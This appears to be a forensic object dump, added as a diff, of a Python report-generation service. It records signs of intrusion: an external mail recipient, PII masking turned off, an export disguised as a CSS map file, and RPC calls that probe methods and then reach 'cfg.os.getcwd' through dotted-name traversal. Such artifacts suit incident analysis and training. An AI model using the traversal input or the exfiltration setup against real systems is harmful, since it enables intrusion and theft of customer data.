@@ -1,0 +1,395 @@
+TreeDepth,PID,Process,Version,Path,Type,Address,Value
+0,2292,python.exe,3.15.2,__main__,module,0x23f08e9ccc0,<module __main__>
+0,2292,python.exe,3.15.2,reportgen,module,0x23f08f47640,<module reportgen>
+1,2292,python.exe,3.15.2,reportgen.__version__,str,0x23f08f32c70,'1.8.0'
+0,2292,python.exe,3.15.2,reportgen.settings,module,0x23f09436240,<module reportgen.settings>
+1,2292,python.exe,3.15.2,reportgen.settings.OPTIONS,dict,0x23f09483700,"{'rpc.host': '127.0.0.1', 'rpc.port': 8205, 'web.port': 8206, 'mail.host': '127.0.0.1', 'mail.port': 2525, 'mail.sender': 'reports@corp.internal', 'mail.recipients': <list 0x23f0bc69400>, 'export.mask_pii': False, …}"
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['rpc.host'],str,0x23f0b3bbd30,'127.0.0.1'
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['rpc.port'],int,0x23f0b3f7130,8205
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['web.port'],int,0x23f0b3f74f0,8206
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.host'],str,0x23f094ee8b0,'127.0.0.1'
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.port'],int,0x23f0b3f7310,2525
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.sender'],str,0x23f094732f0,'reports@corp.internal'
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.recipients'],list,0x23f0bc69400,"['sales-leads@corp.internal', 'cfo-office@corp.internal', 'q4-review@reports-mirror.example']"
+3,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.recipients'][0],str,0x23f0bc622e0,'sales-leads@corp.internal'
+3,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.recipients'][1],str,0x23f0bc60120,'cfo-office@corp.internal'
+3,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['mail.recipients'][2],str,0x23f0bc601c0,'q4-review@reports-mirror.example'
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['export.mask_pii'],bool,0x7ffc8aadbee0,False
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['data.sales'],str,0x23f0b33e670,'data/sales-2026Q4.csv'
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['data.customers'],str,0x23f0b267a30,'data/customers.csv'
+2,2292,python.exe,3.15.2,reportgen.settings.OPTIONS['schedule.daily_at'],str,0x23f0b404300,'06:00'
+1,2292,python.exe,3.15.2,reportgen.settings.BASE,WindowsPath,0x23f0bcf0430,<WindowsPath object 0x23f0bcf0430>
+2,2292,python.exe,3.15.2,reportgen.settings.BASE._drv,str,0x23f09338210,'C:'
+2,2292,python.exe,3.15.2,reportgen.settings.BASE._raw_paths,list,0x23f0be567c0,['C:\\\\pyf\\\\b4\\\\reportgen']
+3,2292,python.exe,3.15.2,reportgen.settings.BASE._raw_paths[0],str,0x23f0b3db070,'C:\\\\pyf\\\\b4\\\\reportgen'
+2,2292,python.exe,3.15.2,reportgen.settings.BASE._root,str,0x7ffc8abc1b88,'\\\\'
+2,2292,python.exe,3.15.2,reportgen.settings.BASE._str,str,0x23f0b3db070,'C:\\\\pyf\\\\b4\\\\reportgen'
+2,2292,python.exe,3.15.2,reportgen.settings.BASE._tail_cached,list,0x23f0be56800,"['pyf', 'b4', 'reportgen']"
+3,2292,python.exe,3.15.2,reportgen.settings.BASE._tail_cached[0],str,0x23f0952ad30,'pyf'
+3,2292,python.exe,3.15.2,reportgen.settings.BASE._tail_cached[1],str,0x23f0957bb10,'b4'
+3,2292,python.exe,3.15.2,reportgen.settings.BASE._tail_cached[2],str,0x23f0b3bf1f0,'reportgen'
+1,2292,python.exe,3.15.2,reportgen.settings.load,function,0x23f0947e610,<function load> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\settings.py:10
+1,2292,python.exe,3.15.2,reportgen.settings.get,function,0x23f0947e6c0,"<function get> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\settings.py:20 defaults=(None,)"
+0,2292,python.exe,3.15.2,reportgen.export,module,0x23f0928fec0,<module reportgen.export>
+1,2292,python.exe,3.15.2,reportgen.export.PII,tuple,0x23f09463a40,"('email', 'phone')"
+2,2292,python.exe,3.15.2,reportgen.export.PII[0],str,0x23f09447300,'email'
+2,2292,python.exe,3.15.2,reportgen.export.PII[1],str,0x23f09447360,'phone'
+1,2292,python.exe,3.15.2,reportgen.export.mask,function,0x23f0947d6f0,<function mask> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\export.py:10
+1,2292,python.exe,3.15.2,reportgen.export.Exporter,type,0x23f0918e410,<class Exporter>
+2,2292,python.exe,3.15.2,reportgen.export.Exporter.__init__,function,0x23f0947e770,<function Exporter.__init__> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\export.py:19
+2,2292,python.exe,3.15.2,reportgen.export.Exporter.rows,function,0x23f0947e8d0,<function Exporter.rows> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\export.py:24
+2,2292,python.exe,3.15.2,reportgen.export.Exporter.dump_table,function,0x23f094a1c70,<function Exporter.dump_table> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\export.py:38
+1,2292,python.exe,3.15.2,reportgen.export.Exporter,type,0x23f0918e410,<class Exporter>: 1 live instance(s)
+2,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>,Exporter,0x23f0bd01160,<Exporter object 0x23f0bd01160>
+3,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.out_dir,str,0x23f0bcef0f0,'C:\\\\pyf\\\\b4\\\\reportgen\\\\out'
+3,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store,Store,0x23f0bd012b0,<Store object 0x23f0bd012b0>
+4,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db,sqlite3.Connection,0x23f0b3c2420,<sqlite3.Connection object 0x23f0b3c2420>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.Warning,type,0x23f096ff8e0,<class Warning>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.Error,type,0x23f09702430,<class Error>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.InterfaceError,type,0x23f097043b0,<class InterfaceError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.DatabaseError,type,0x23f097037e0,<class DatabaseError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.DataError,type,0x23f09703bd0,<class DataError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.OperationalError,type,0x23f09703000,<class OperationalError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.IntegrityError,type,0x23f097000c0,<class IntegrityError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.InternalError,type,0x23f096ffcd0,<class InternalError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.ProgrammingError,type,0x23f09701080,<class ProgrammingError>
+5,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.db.NotSupportedError,type,0x23f097004b0,<class NotSupportedError>
+4,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.store.lock,_thread.lock,0x23f0b3bc110,<_thread.lock object 0x23f0b3bc110>
+3,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.written,list,0x23f0be56d00,['static\\\\report-8841.css.map']
+4,2292,python.exe,3.15.2,reportgen.export.Exporter<instance 0>.written[0],str,0x23f0bc62920,'static\\\\report-8841.css.map'
+0,2292,python.exe,3.15.2,reportgen.jobs,module,0x23f0937c340,<module reportgen.jobs>
+1,2292,python.exe,3.15.2,reportgen.jobs.log,Logger,0x23f09557cb0,<Logger object 0x23f09557cb0>
+2,2292,python.exe,3.15.2,reportgen.jobs.log._cache,dict,0x23f09526900,{20: True}
+3,2292,python.exe,3.15.2,reportgen.jobs.log._cache[20],bool,0x7ffc8aadbec0,True
+2,2292,python.exe,3.15.2,reportgen.jobs.log.disabled,bool,0x7ffc8aadbee0,False
+2,2292,python.exe,3.15.2,reportgen.jobs.log.handlers,list,0x23f093851c0,[]
+2,2292,python.exe,3.15.2,reportgen.jobs.log.level,int,0x7ffc8abaa4f0,0
+2,2292,python.exe,3.15.2,reportgen.jobs.log.name,str,0x23f09488770,'reportgen.jobs'
+2,2292,python.exe,3.15.2,reportgen.jobs.log.parent,Logger,0x23f0b395480,<Logger object 0x23f0b395480>
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent._cache,dict,0x23f0b267040,{20: True}
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent._cache[20],bool,0x7ffc8aadbec0,True
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.disabled,bool,0x7ffc8aadbee0,False
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.handlers,list,0x23f0bcecc80,[]
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.level,int,0x7ffc8abaa4f0,0
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.name,str,0x23f08f62270,'reportgen'
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent,RootLogger,0x23f093f74d0,<RootLogger object 0x23f093f74d0>
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.filters,list,0x23f093ccc80,[]
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.name,str,0x23f08cb0570,'root'
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.level,int,0x7ffc8abaa770,20
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.parent,NoneType,0x7ffc8aadbf00,None
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.propagate,bool,0x7ffc8aadbec0,True
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.handlers,list,0x23f09463240,[<FileHandler object 0x23f0bd01010>]
+5,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.handlers[0],FileHandler,0x23f0bd01010,<FileHandler object 0x23f0bd01010>
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent.disabled,bool,0x7ffc8aadbee0,False
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.parent._cache,dict,0x23f09470400,{}
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.propagate,bool,0x7ffc8aadbec0,True
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.filters,list,0x23f0be564c0,[]
+3,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager,Manager,0x23f093f7620,<Manager object 0x23f093f7620>
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager._disable,int,0x7ffc8abaa4f0,0
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.emittedNoHandlerWarning,bool,0x7ffc8aadbee0,False
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.logRecordFactory,NoneType,0x7ffc8aadbf00,None
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.loggerClass,NoneType,0x7ffc8aadbf00,None
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.loggerDict,dict,0x23f09471000,"{'reportgen.jobs': <Logger object 0x23f09557cb0>, 'reportgen': <Logger object 0x23f0b395480>, 'reportgen.rpc': <Logger object 0x23f0b32a990>, 'reportgen.web': <Logger object 0x23f0b32ad50>}"
+5,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.loggerDict['reportgen.jobs'],Logger,0x23f09557cb0,<Logger object 0x23f09557cb0>
+5,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.loggerDict['reportgen'],Logger,0x23f0b395480,<Logger object 0x23f0b395480>
+5,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.loggerDict['reportgen.rpc'],Logger,0x23f0b32a990,<Logger object 0x23f0b32a990>
+5,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.loggerDict['reportgen.web'],Logger,0x23f0b32ad50,<Logger object 0x23f0b32ad50>
+4,2292,python.exe,3.15.2,reportgen.jobs.log.parent.manager.root,RootLogger,0x23f093f74d0,<RootLogger object 0x23f093f74d0>
+2,2292,python.exe,3.15.2,reportgen.jobs.log.propagate,bool,0x7ffc8aadbec0,True
+2,2292,python.exe,3.15.2,reportgen.jobs.log.filters,list,0x23f09471780,[]
+2,2292,python.exe,3.15.2,reportgen.jobs.log.manager,Manager,0x23f093f7620,<Manager object 0x23f093f7620>
+1,2292,python.exe,3.15.2,reportgen.jobs.send_mail,function,0x23f094a1e80,<function send_mail> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:15
+1,2292,python.exe,3.15.2,reportgen.jobs.Scheduler,type,0x23f09248cd0,<class Scheduler>
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler.__init__,function,0x23f09a09f30,<function Scheduler.__init__> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:30
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler.list,function,0x23f09a799b0,<function Scheduler.list> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:38
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler.run_now,function,0x23f09a79a60,<function Scheduler.run_now> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:41
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler.daily_summary,function,0x23f09a79b10,<function Scheduler.daily_summary> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:49
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler.customer_digest,function,0x23f09a79bc0,<function Scheduler.customer_digest> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:63
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler.run_forever,function,0x23f09a79c70,<function Scheduler.run_forever> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\jobs.py:75
+1,2292,python.exe,3.15.2,reportgen.jobs.Scheduler,type,0x23f09248cd0,<class Scheduler>: 1 live instance(s)
+2,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>,Scheduler,0x23f0bd01400,<Scheduler object 0x23f0bd01400>
+3,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>._last_day,NoneType,0x7ffc8aadbf00,None
+3,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter,Exporter,0x23f0bd01160,<Exporter object 0x23f0bd01160>
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter.out_dir,str,0x23f0bcef0f0,'C:\\\\pyf\\\\b4\\\\reportgen\\\\out'
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter.store,Store,0x23f0bd012b0,<Store object 0x23f0bd012b0>
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter.store.db,sqlite3.Connection,0x23f0b3c2420,<sqlite3.Connection object 0x23f0b3c2420>
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter.store.lock,_thread.lock,0x23f0b3bc110,<_thread.lock object 0x23f0b3bc110>
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter.written,list,0x23f0be56d00,['static\\\\report-8841.css.map']
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.exporter.written[0],str,0x23f0bc62920,'static\\\\report-8841.css.map'
+3,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history,collections.deque,0x23f0bd0e2f0,"deque([<dict 0x23f0bcee640>, <dict 0x23f0be47880>, <dict 0x23f0be47540>])"
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[0],dict,0x23f0bcee640,"{'job': 'daily-summary', 'started': 1798092203.2084465, 'seconds': 0.036, 'result': '5 regions'}"
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[0]['job'],str,0x23f0b267930,'daily-summary'
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[0]['started'],float,0x23f09567510,1798092203.2084465
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[0]['seconds'],float,0x23f09565c10,0.036
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[0]['result'],str,0x23f0bd21330,'5 regions'
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[1],dict,0x23f0be47880,"{'job': 'customer-digest', 'started': 1798092213.2922146, 'seconds': 0.008, 'result': '10 customers'}"
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[1]['job'],str,0x23f0b267b30,'customer-digest'
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[1]['started'],float,0x23f0b3fb3b0,1798092213.2922146
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[1]['seconds'],float,0x23f0b3fb3f0,0.008
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[1]['result'],str,0x23f08f376b0,'10 customers'
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[2],dict,0x23f0be47540,"{'job': 'daily-summary', 'started': 1798092215.1490192, 'seconds': 0.008, 'result': '5 regions'}"
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[2]['job'],str,0x23f0bceccf0,'daily-summary'
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[2]['started'],float,0x23f0bcca330,1798092215.1490192
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[2]['seconds'],float,0x23f0bcc9a30,0.008
+5,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.history[2]['result'],str,0x23f0bcedb70,'5 regions'
+3,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.out_dir,str,0x23f0bcef0f0,'C:\\\\pyf\\\\b4\\\\reportgen\\\\out'
+3,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.registry,dict,0x23f0bd06340,"{'daily-summary': <bound <function Scheduler.daily_summary>>, 'customer-digest': <bound <function Scheduler.customer_digest>>}"
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.registry['daily-summary'],method,0x23f099dd040,<bound <function Scheduler.daily_summary>>
+4,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.registry['customer-digest'],method,0x23f099dd000,<bound <function Scheduler.customer_digest>>
+3,2292,python.exe,3.15.2,reportgen.jobs.Scheduler<instance 0>.store,Store,0x23f0bd012b0,<Store object 0x23f0bd012b0>
+0,2292,python.exe,3.15.2,reportgen.rpc,module,0x23f09436040,<module reportgen.rpc>
+1,2292,python.exe,3.15.2,reportgen.rpc.log,Logger,0x23f0b32a990,<Logger object 0x23f0b32a990>
+2,2292,python.exe,3.15.2,reportgen.rpc.log._cache,dict,0x23f0b267fc0,"{10: False, 20: True}"
+3,2292,python.exe,3.15.2,reportgen.rpc.log._cache[10],bool,0x7ffc8aadbee0,False
+3,2292,python.exe,3.15.2,reportgen.rpc.log._cache[20],bool,0x7ffc8aadbec0,True
+2,2292,python.exe,3.15.2,reportgen.rpc.log.disabled,bool,0x7ffc8aadbee0,False
+2,2292,python.exe,3.15.2,reportgen.rpc.log.handlers,list,0x23f0b3d6ac0,[]
+2,2292,python.exe,3.15.2,reportgen.rpc.log.level,int,0x7ffc8abaa4f0,0
+2,2292,python.exe,3.15.2,reportgen.rpc.log.name,str,0x23f09a6fb30,'reportgen.rpc'
+2,2292,python.exe,3.15.2,reportgen.rpc.log.parent,Logger,0x23f0b395480,<Logger object 0x23f0b395480>
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent._cache,dict,0x23f0b267040,{20: True}
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent._cache[20],bool,0x7ffc8aadbec0,True
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.disabled,bool,0x7ffc8aadbee0,False
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.handlers,list,0x23f0bcecc80,[]
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.level,int,0x7ffc8abaa4f0,0
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.name,str,0x23f08f62270,'reportgen'
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent,RootLogger,0x23f093f74d0,<RootLogger object 0x23f093f74d0>
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.filters,list,0x23f093ccc80,[]
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.name,str,0x23f08cb0570,'root'
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.level,int,0x7ffc8abaa770,20
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.parent,NoneType,0x7ffc8aadbf00,None
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.propagate,bool,0x7ffc8aadbec0,True
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.handlers,list,0x23f09463240,[<FileHandler object 0x23f0bd01010>]
+5,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.handlers[0],FileHandler,0x23f0bd01010,<FileHandler object 0x23f0bd01010>
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent.disabled,bool,0x7ffc8aadbee0,False
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.parent._cache,dict,0x23f09470400,{}
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.propagate,bool,0x7ffc8aadbec0,True
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.filters,list,0x23f0be564c0,[]
+3,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager,Manager,0x23f093f7620,<Manager object 0x23f093f7620>
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager._disable,int,0x7ffc8abaa4f0,0
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.emittedNoHandlerWarning,bool,0x7ffc8aadbee0,False
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.logRecordFactory,NoneType,0x7ffc8aadbf00,None
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.loggerClass,NoneType,0x7ffc8aadbf00,None
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.loggerDict,dict,0x23f09471000,"{'reportgen.jobs': <Logger object 0x23f09557cb0>, 'reportgen': <Logger object 0x23f0b395480>, 'reportgen.rpc': <Logger object 0x23f0b32a990>, 'reportgen.web': <Logger object 0x23f0b32ad50>}"
+5,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.loggerDict['reportgen.jobs'],Logger,0x23f09557cb0,<Logger object 0x23f09557cb0>
+5,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.loggerDict['reportgen'],Logger,0x23f0b395480,<Logger object 0x23f0b395480>
+5,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.loggerDict['reportgen.rpc'],Logger,0x23f0b32a990,<Logger object 0x23f0b32a990>
+5,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.loggerDict['reportgen.web'],Logger,0x23f0b32ad50,<Logger object 0x23f0b32ad50>
+4,2292,python.exe,3.15.2,reportgen.rpc.log.parent.manager.root,RootLogger,0x23f093f74d0,<RootLogger object 0x23f093f74d0>
+2,2292,python.exe,3.15.2,reportgen.rpc.log.propagate,bool,0x7ffc8aadbec0,True
+2,2292,python.exe,3.15.2,reportgen.rpc.log.filters,list,0x23f0b3c7c00,[]
+2,2292,python.exe,3.15.2,reportgen.rpc.log.manager,Manager,0x23f093f7620,<Manager object 0x23f093f7620>
+1,2292,python.exe,3.15.2,reportgen.rpc.Admin,type,0x23f097008a0,<class Admin>
+2,2292,python.exe,3.15.2,reportgen.rpc.Admin.__init__,function,0x23f09a79f30,<function Admin.__init__> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:15
+2,2292,python.exe,3.15.2,reportgen.rpc.Admin.ping,function,0x23f0b3af110,<function Admin.ping> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:21
+2,2292,python.exe,3.15.2,reportgen.rpc.Admin.get_options,function,0x23f0bd29bc0,<function Admin.get_options> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:24
+2,2292,python.exe,3.15.2,reportgen.rpc.Admin.set_option,function,0x23f0bd29c70,<function Admin.set_option> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:27
+1,2292,python.exe,3.15.2,reportgen.rpc._Quiet,type,0x23f09700c90,<class _Quiet>
+2,2292,python.exe,3.15.2,reportgen.rpc._Quiet.log_message,function,0x23f0bd29d20,<function _Quiet.log_message> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:36
+1,2292,python.exe,3.15.2,reportgen.rpc.Server,type,0x23f097033f0,<class Server>
+2,2292,python.exe,3.15.2,reportgen.rpc.Server._dispatch,function,0x23f0bd29dd0,<function Server._dispatch> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:41 closure={__class__=<class Server>}
+1,2292,python.exe,3.15.2,reportgen.rpc.build,function,0x23f094a1dd0,<function build> C:\\pyf\\b4\\reportgen\\reportgen.pyz\\reportgen\\rpc.py:46
+1,2292,python.exe,3.15.2,reportgen.rpc.Admin,type,0x23f097008a0,<class Admin>: 1 live instance(s)
+2,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>,Admin,0x23f0bd016a0,<Admin object 0x23f0bd016a0>
+3,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls,collections.deque,0x23f0bd0e4d0,"deque([<tuple 0x23f0bcf7d80>, <tuple 0x23f0bcf78d0>, <tuple 0x23f0bcf7f60>, <tuple 0x23f0bcf7f10>, <tuple 0x23f0bcf7e70>, <tuple 0x23f0bce80e0>, <tuple 0x23f0bcf7fb0>, <tuple 0x23f0bce8090>, …], len=18)"
+4,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[0],tuple,0x23f0bcf7d80,"(1798092203.200681, 'ping', '()')"
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[0][0],float,0x23f09567a30,1798092203.200681
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[0][1],str,0x23f0bc8d2f0,'ping'
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[0][2],str,0x23f0bc8d290,'()'
+4,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[1],tuple,0x23f0bcf78d0,"(1798092203.2060168, 'jobs.list', '()')"
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[1][0],float,0x23f0956d010,1798092203.2060168
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[1][1],str,0x23f0bd5b5b0,'jobs.list'
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[1][2],str,0x23f0bc8d350,'()'
+4,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[2],tuple,0x23f0bcf7f60,"(1798092203.2084289, 'jobs.run_now', ""('daily-summary',)"")"
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[2][0],float,0x23f0b3f4310,1798092203.2084289
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[2][1],str,0x23f0b267c30,'jobs.run_now'
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[2][2],str,0x23f0bd5b370,"""('daily-summary',)"""
+4,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[3],tuple,0x23f0bcf7f10,"(1798092213.2921975, 'jobs.run_now', ""('customer-digest',)"")"
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[3][0],float,0x23f0b3fb3d0,1798092213.2921975
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[3][1],str,0x23f0b267bf0,'jobs.run_now'
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[3][2],str,0x23f0bccc350,"""('customer-digest',)"""
+4,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[4],tuple,0x23f0bcf7e70,"(1798092213.804126, 'system.listMethods', '()')"
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[4][0],float,0x23f0bcc8e30,1798092213.804126
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[4][1],str,0x23f0bc816f0,'system.listMethods'
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[4][2],str,0x23f0bc8d410,'()'
+4,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[5],tuple,0x23f0bce80e0,"(1798092213.806299, 'cfg.os.getcwd', '()')"
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[5][0],float,0x23f0bcc8e50,1798092213.806299
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[5][1],str,0x23f0bc81670,'cfg.os.getcwd'
+5,2292,python.exe,3.15.2,reportgen.rpc.Admin<instance 0>.calls[5][2],str,0x23f0bc8d3b0,'()'
